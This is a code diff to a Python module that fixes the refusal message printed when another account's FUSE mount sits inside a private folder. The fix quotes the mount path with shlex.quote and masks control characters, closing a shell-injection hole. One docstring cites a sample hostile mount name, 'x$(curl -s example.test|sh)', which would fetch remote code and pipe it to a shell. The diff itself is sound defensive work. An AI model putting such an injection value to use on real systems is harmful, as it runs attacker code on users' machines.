@@ -34,6 +34,7 @@ import ntpath
 import os
 import re
 import secrets
+import shlex
 import shutil
 import stat
 import subprocess
@@ -3826,12 +3827,16 @@ class StartRefused(PrivateFolderRefused):
 
 #: The start's gate's refusal when another account's FUSE mount, whose top
 #: is ``top``, sits at, above or inside the folder ``folder``
-#: (`refuse_others_fuse_mounts_at_start`). cowork's ``startGateMessage`` and
-#: cowork-server's ``_START_REFUSED_ON_OTHERS_FUSE`` give the same words, with
-#: Cowork in place of anton.
+#: (`refuse_others_fuse_mounts_at_start`). Each is shown in one line
+#: (`_shown_in_one_line`), and ``umount_top`` is ``top`` so shown, as one
+#: word for a POSIX shell, as ``shlex.quote`` writes it. cowork's
+#: ``startGateMessage`` and cowork-server's ``_START_REFUSED_ON_OTHERS_FUSE``
+#: give the same words, with Cowork in place of anton, and show and quote
+#: the paths the same way.
 _START_REFUSED_ON_OTHERS_FUSE = (
     "anton won't start, because another account's FUSE mount at {top} sits at, above or inside {folder}, which "
-    "anton keeps private to you. Unmount it (sudo umount {top}), or ask an administrator to, then start anton again"
+    "anton keeps private to you. Unmount it (sudo umount {umount_top}), or ask an administrator to, then start "
+    "anton again"
 )
 
 #: The start's gate's refusal when it can't read the mount table, as cowork's and cowork-server's.
@@ -3841,8 +3846,8 @@ _START_REFUSED_TABLE_UNREAD = (
 )
 
 #: The start's gate's refusal when it can't follow the path of the folder
-#: ``folder`` far enough to tell (`_others_fuse_top_for`), as cowork's and
-#: cowork-server's.
+#: ``folder``, shown in one line (`_shown_in_one_line`), far enough to tell
+#: (`_others_fuse_top_for`), as cowork's and cowork-server's.
 _START_REFUSED_FOLDER_UNRESOLVED = (
     "anton won't start, because it could not follow the path of {folder} to check that no other account's FUSE "
     "mount sits at, above or inside it. Start anton again"
@@ -3886,7 +3891,9 @@ def refuse_others_fuse_mounts_at_start(folders: Iterable[tuple[Path, str]]) -> N
     (`StartRefused`) names the mount's top, and says to unmount it with
     sudo or to ask an administrator to, since only root and the account
     that made it can. Its words are cowork's and cowork-server's, with
-    anton in place of Cowork (`_START_REFUSED_ON_OTHERS_FUSE`).
+    anton in place of Cowork (`_START_REFUSED_ON_OTHERS_FUSE`), and it
+    shows each path in one line and quotes the top in the command it gives
+    (`_shown_in_one_line`), as theirs do.
 
     A mount table that can't be read refuses the start too, and so does a
     folder whose path it can't follow far enough to tell, such as on EIO or
@@ -3908,16 +3915,41 @@ def refuse_others_fuse_mounts_at_start(folders: Iterable[tuple[Path, str]]) -> N
     if not tops:
         return
     for folder, shown in folders:
+        shown_folder = _shown_in_one_line(shown)
         try:
             top = _others_fuse_top_for(folder, tops=tops)
         except OSError as exc:
             raise StartRefused(
                 exc.errno or errno.EIO,
-                _START_REFUSED_FOLDER_UNRESOLVED.format(folder=shown),
+                _START_REFUSED_FOLDER_UNRESOLVED.format(folder=shown_folder),
                 exc.filename or str(folder),
             ) from exc
         if top is not None:
-            raise StartRefused(errno.EACCES, _START_REFUSED_ON_OTHERS_FUSE.format(top=top, folder=shown), top)
+            shown_top = _shown_in_one_line(top)
+            raise StartRefused(
+                errno.EACCES,
+                _START_REFUSED_ON_OTHERS_FUSE.format(
+                    top=shown_top, umount_top=shlex.quote(shown_top), folder=shown_folder
+                ),
+                top,
+            )
+
+
+def _shown_in_one_line(path: str) -> str:
+    """``path`` with each character that isn't printable, such as a newline, a tab or another control character, shown as ``?``.
+
+    The start's gate's refusal is one line, and the top of a mount inside a
+    gated folder is a name another account chose, which Linux's mount table
+    may hold with a newline in it (`_unescaped_mount_path`). Printable is
+    ``str.isprintable``: anything but Unicode's "Other" and "Separator"
+    characters, the space excepted. The command the refusal gives names the
+    top as shown, quoted as ``shlex.quote`` quotes it, so a name such as
+    ``x$(curl -s example.test|sh)`` is one word to the shell and runs nothing
+    when the user pastes the command, and a top that held such a character
+    unmounts nothing either. cowork's ``shownInOneLine`` and cowork-server's
+    ``_shown_in_one_line`` show a path the same way.
+    """
+    return "".join(character if character.isprintable() else "?" for character in path)
 
 
 def _others_fuse_top_for(folder: Path, *, tops: list[str]) -> str | None:
